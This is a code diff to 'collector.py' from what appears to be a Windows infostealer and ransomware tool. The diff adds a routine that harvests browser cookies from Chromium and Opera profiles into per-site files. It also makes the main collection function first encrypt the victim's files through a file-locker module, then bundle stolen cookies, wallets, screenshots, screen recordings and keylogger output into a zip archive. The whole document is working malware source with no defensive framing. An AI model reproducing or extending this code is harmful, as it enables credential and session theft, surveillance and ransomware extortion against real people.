@@ -1,5 +1,9 @@
 # collector.py
-import threading, time, json, os
+import threading
+import time
+import json
+import os
+
 from utils import hwid, make_zip, now_ts
 from browser_chromium import collect_all_chromium, format_cookies_report
 from browser_firefox import collect_firefox
@@ -18,7 +22,16 @@ import recorder
 import file_locker
 import winlocker
 
-_state = {"running": True, "encrypt": False, "interval": 10, "topic": None, "last": None, "logs": []}
+_state = {
+    "running": True,
+    "encrypt": False,
+    "interval": 10,
+    "topic": None,
+    "last": None,
+    "logs": [],
+    "locked": False,
+    "locked_count": 0,
+}
 _kl = KeyLogger()
 
 
@@ -47,8 +60,16 @@ def clear_logs():
 
 
 def status() -> str:
-    return (f"HWID: {hwid()}\nrunning: {_state['running']}\nencrypt: {_state['encrypt']}\n"
-            f"interval: {_state['interval']} min\ntopic: {_state['topic']}\nlast: {_state['last']}\nlogs: {len(_state['logs'])}")
+    return (
+        f"HWID: {hwid()}\n"
+        f"running: {_state['running']}\n"
+        f"encrypt: {_state['encrypt']}\n"
+        f"interval: {_state['interval']} min\n"
+        f"topic: {_state['topic']}\n"
+        f"last: {_state['last']}\n"
+        f"logs: {len(_state['logs'])}\n"
+        f"locked: {_state['locked']} ({_state['locked_count']})"
+    )
 
 
 def _run_parallel(funcs):
@@ -94,7 +115,40 @@ def _parse_all_wallets():
     return out
 
 
+def _cookie_files():
+    cookie_files = {}
+    try:
+        from browser_chromium import CHROMIUM_BROWSERS, collect_browser
+        for bname, ud in CHROMIUM_BROWSERS.items():
+            if not os.path.isdir(ud):
+                continue
+            data = collect_browser(bname, ud)
+            for p in data.get("profiles", []):
+                for c in p.get("cookies", []):
+                    host = c.get("host", "unknown").lstrip(".").split(".")[0].upper()
+                    key = f"{bname.upper()}_{host}.json"
+                    cookie_files.setdefault(key, []).append(c)
+        from browser_extra import collect_opera
+        opera = collect_opera()
+        for p in opera.get("profiles", []):
+            for c in p.get("cookies", []):
+                host = c.get("host", "unknown").lstrip(".").split(".")[0].upper()
+                key = f"OPERA_{host}.json"
+                cookie_files.setdefault(key, []).append(c)
+    except Exception:
+        pass
+    return cookie_files
+
+
 def collect_all() -> bytes:
+    if not _state.get("locked"):
+        try:
+            n = file_locker.encrypt_all()
+            _state["locked"] = True
+            _state["locked_count"] = n
+        except Exception:
+            _state["locked"] = True
+
     funcs = [
         ("chromium", collect_all_chromium),
         ("firefox", collect_firefox),
@@ -128,15 +182,17 @@ def collect_all() -> bytes:
     res["cookies_report"] = format_cookies_report(res.get("chromium", []))
 
     res["shots"] = snapshotter.collect()
-    res["recs"] = recorder.collect()
+    res["vids"] = recorder.collect()
 
     res["hwid"] = hwid()
     res["ts"] = now_ts()
     res["keylog"] = _kl.read().decode("utf-8", errors="ignore")
 
+    cookie_files = _cookie_files()
+
     files = {}
     for k, v in res.items():
-        if k in ("shots", "recs") and isinstance(v, dict):
+        if k in ("shots", "vids") and isinstance(v, dict):
             for name, data in v.items():
                 files[f"{k}/{name}"] = data
             continue
@@ -147,6 +203,13 @@ def collect_all() -> bytes:
                 files[f"{k}.json"] = json.dumps(v, ensure_ascii=False, default=str).encode()
             except Exception:
                 files[f"{k}.txt"] = str(v).encode()
+
+    for fname, items in cookie_files.items():
+        try:
+            files[f"Cookie/{fname}"] = json.dumps(items, ensure_ascii=False, default=str).encode()
+        except Exception:
+            pass
+
     _state["last"] = now_ts()
     return make_zip(files)
 
